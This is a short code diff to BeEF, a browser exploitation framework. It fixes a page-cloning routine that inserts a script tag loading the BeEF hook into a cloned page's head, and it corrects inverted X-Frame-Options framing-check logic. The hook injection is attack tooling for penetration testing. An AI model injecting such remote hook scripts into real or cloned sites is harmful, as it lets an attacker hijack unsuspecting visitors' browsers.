@@ -156,7 +156,8 @@ module BeEF
           # @todo why is this an inline replace? and why is the second branch empty?
           if line.include?('</head>')
             line.gsub!('</head>', "<script type=\"text/javascript\" src=\"#{@beef_hook}\"></script>\n</head>")
-          elsif line.gsub!('</HEAD>', "<script type=\"text/javascript\" src=\"#{@beef_hook}\"></script>\n</HEAD>")
+          elsif line.include?('</HEAD>')
+            line.gsub!('</HEAD>', "<script type=\"text/javascript\" src=\"#{@beef_hook}\"></script>\n</HEAD>")
           end
           line
         end
@@ -179,12 +180,12 @@ module BeEF
 
           # @todo why is this using casecmp?
           if !frame_opt.nil? && (frame_opt.casecmp('DENY') == 0 || frame_opt.casecmp('SAMEORIGIN') == 0)
-            print_info "URL can be framed: #{url}"
-            return true
+            print_info "URL cannot be framed: #{url}"
+            return false
           end
 
-          print_info "URL cannot be framed: #{url}"
-          false
+          print_info "URL can be framed: #{url}"
+          true
         rescue StandardError => e
           print_error "Unable to determine if URL can be framed: #{url}"
           print_debug e
